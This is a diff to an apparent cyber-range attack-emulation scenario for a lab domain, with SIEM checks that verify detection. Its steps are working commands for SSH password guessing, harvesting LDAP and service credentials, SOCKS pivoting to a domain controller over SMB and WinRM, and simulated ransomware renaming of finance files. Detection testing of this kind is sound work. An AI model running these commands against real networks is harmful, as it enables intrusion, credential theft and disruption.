@@ -3,7 +3,7 @@
     {
       "title": "Guess the password of the VPN machine",
       "on_node": "affiliate",
-      "command": "printf '%s\\n' 123456 password letmein vpn2024 qwerty welcome root changeme fortinet cisco admin > /tmp/words.txt; nxc ssh 10.81.30.5 -u admin -p /tmp/words.txt | tee /tmp/guess.txt",
+      "command": "printf '%s\\n' 123456 password letmein vpn2024 qwerty welcome root changeme fortinet cisco admin > /tmp/words.txt; nxc ssh vpn-edge -u admin -p /tmp/words.txt | tee /tmp/guess.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -21,7 +21,7 @@
     {
       "title": "Log in and find the domain login that the VPN uses",
       "on_node": "affiliate",
-      "command": "sshpass -p admin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@10.81.30.5 cat /opt/vpn/ldap.conf | tee /tmp/ldap.conf",
+      "command": "sshpass -p admin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@vpn-edge cat /opt/vpn/ldap.conf | tee /tmp/ldap.conf",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -31,7 +31,7 @@
     {
       "title": "Use the VPN machine as a bridge to the domain controller",
       "on_node": "affiliate",
-      "command": "pkill -f '[1]27.0.0.1:1080'; sshpass -p admin ssh -f -N -D 127.0.0.1:1080 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@10.81.30.5 </dev/null >/dev/null 2>&1; sleep 2; proxychains4 -q -f /etc/proxychains-lab.conf nxc smb 10.81.30.20 -d labforge.local -u svc-vpn -p 'VpnBind!2024' | tee /tmp/dc.txt",
+      "command": "pkill -f '[1]27.0.0.1:1080'; sshpass -p admin ssh -f -N -D 127.0.0.1:1080 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@vpn-edge </dev/null >/dev/null 2>&1; sleep 2; proxychains4 -q -f /etc/proxychains-lab.conf nxc smb lab-dc -d labforge.local -u svc-vpn -p 'VpnBind!2024' | tee /tmp/dc.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -43,13 +43,13 @@
       "verify": {
         "kind": "exec",
         "on_node": "siem",
-        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100260\"' | grep -q '10.81.30\\.5\"' "
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100260\"' | grep -qF \"\\\"$(getent hosts vpn-edge | awk '{print $1}')\\\"\" "
       }
     },
     {
       "title": "A script on the domain controller holds the password of the file server",
       "on_node": "affiliate",
-      "command": "proxychains4 -q -f /etc/proxychains-lab.conf nxc winrm 10.81.30.20 -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'type C:\\Scripts\\backup.cmd' | tee /tmp/backup.txt",
+      "command": "proxychains4 -q -f /etc/proxychains-lab.conf nxc winrm --http-timeout 40 lab-dc -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'type C:\\Scripts\\backup.cmd' | tee /tmp/backup.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -59,7 +59,7 @@
     {
       "title": "Rename the finance files as ransomware would, and leave a note",
       "on_node": "affiliate",
-      "command": "echo 'Exercise only. Nothing is encrypted.' > /tmp/README-RECOVER.txt; proxychains4 -q -f /etc/proxychains-lab.conf smbclient //10.81.30.30/finance -U 'svc-backup%ChangeMeOnce!' -c 'rename finance-1.txt finance-1.txt.locked; rename finance-2.txt finance-2.txt.locked; rename finance-3.txt finance-3.txt.locked; rename finance-4.txt finance-4.txt.locked; rename finance-5.txt finance-5.txt.locked; rename finance-6.txt finance-6.txt.locked; rename finance-7.txt finance-7.txt.locked; rename finance-8.txt finance-8.txt.locked; put /tmp/README-RECOVER.txt README-RECOVER.txt'",
+      "command": "echo 'Exercise only. Nothing is encrypted.' > /tmp/README-RECOVER.txt; proxychains4 -q -f /etc/proxychains-lab.conf smbclient //files/finance -U 'svc-backup%ChangeMeOnce!' -c 'rename finance-1.txt finance-1.txt.locked; rename finance-2.txt finance-2.txt.locked; rename finance-3.txt finance-3.txt.locked; rename finance-4.txt finance-4.txt.locked; rename finance-5.txt finance-5.txt.locked; rename finance-6.txt finance-6.txt.locked; rename finance-7.txt finance-7.txt.locked; rename finance-8.txt finance-8.txt.locked; put /tmp/README-RECOVER.txt README-RECOVER.txt'",
       "verify": {
         "kind": "exec",
         "on_node": "files",
